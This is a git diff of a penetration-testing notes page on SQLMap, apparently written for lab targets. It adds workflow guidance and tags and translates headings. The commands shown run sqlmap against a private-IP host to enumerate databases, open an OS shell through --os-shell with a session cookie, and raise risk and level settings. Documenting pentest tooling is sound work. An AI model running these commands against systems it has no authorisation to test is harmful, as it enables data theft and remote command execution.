@@ -1,11 +1,22 @@
 ---
 description: >-
-  SQLMap usage notes for detecting and exploiting SQL injection, enumerating databases, dumping data, and opening SQL shells.
+  SQLMap penetration testing notes for SQL injection detection, DBMS fingerprinting, database enumeration, table and column discovery, data dumping, cookie-based testing, risk and level tuning, OS shell workflows, SQLite testing, and manual SQL injection validation.
 icon: database
 tags:
   - sqlmap
   - sql-injection
   - database-enumeration
+  - dbms-fingerprinting
+  - union-sql-injection
+  - sqlite-injection
+  - mysql-injection
+  - data-dumping
+  - os-shell
+  - cookie-testing
+  - burp-suite-request
+  - manual-sql-injection
+  - web-application-pentesting
+  - database-extraction
 layout:
   width: default
   title:
@@ -31,6 +42,16 @@ layout:
 {% hint style="info" %}
 **SQLMap** is an open-source penetration testing tool specifically designed to detect and exploit SQL injection vulnerabilities in web applications. It automates the process of detecting and exploiting SQL vulnerabilities by interacting with the underlying databases. SQLMap is used by IT security professionals and security researchers to assess the security of web applications by identifying and exploiting SQL-related security vulnerabilities.
 {% endhint %}
+
+## SQLMap Workflow
+
+1. Capture or build the vulnerable request, including cookies, headers, and the injectable parameter.
+2. Fingerprint the DBMS when possible and tune `--risk`, `--level`, and `--dbms` only after confirming behavior.
+3. Enumerate databases, tables, columns, and target records with the smallest query scope that proves impact.
+4. Dump only the data required for the assessment objective and preserve the exact command line for reporting.
+5. Validate the finding manually when the report needs a minimal proof of concept without automation.
+
+## Common SQLMap Operations
 
 ## List databases:
 
@@ -64,7 +85,7 @@ sqlmap -u 'http://192.168.71.147/dashboard.php?id=1' -D darkhole_2 --columns --c
 
 <figure><img src="../../.gitbook/assets/image (2010).png" alt=""><figcaption></figcaption></figure>
 
-## Console interactive :
+## Interactive Console:
 
 ```bash
 sqlmap -u 'http://192.168.71.147/dashboard.php?id=1' --cookie "PHPSESSID=s9f7kln1lfhumqfo556rs7svvt" --os-shell --batch
@@ -72,7 +93,7 @@ sqlmap -u 'http://192.168.71.147/dashboard.php?id=1' --cookie "PHPSESSID=s9f7kln
 
 ## Interesting parameters:
 
-#### Indiquer le niveau de risque et de profondeur de l'attaque :
+#### Set the attack risk and depth:
 
 ```bash
 sqlmap -u 'http://192.168.71.147/dashboard.php?id=1' --cookie "PHPSESSID=s9f7kln1lfhumqfo556rs7svvt" --dbms mysql --risk 3 --level 4
